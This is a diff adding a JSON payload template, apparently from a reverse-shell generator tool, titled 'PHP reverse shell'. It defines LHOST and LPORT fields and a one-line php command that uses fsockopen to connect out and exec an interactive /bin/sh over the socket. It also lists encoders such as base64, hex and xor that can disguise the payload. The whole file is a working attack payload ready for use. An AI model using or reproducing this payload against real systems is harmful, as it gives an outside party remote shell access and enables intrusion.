@@ -1,0 +1,38 @@
+{
+  "id": "revshell.php",
+  "category": "revshell",
+  "name": "PHP reverse shell",
+  "description": "fsockopen + exec with fd 3 redirection.",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "php -r '$sock=fsockopen(\"{{lhost}}\",{{lport}});exec(\"/bin/sh -i <&3 >&3 2>&3\");'",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
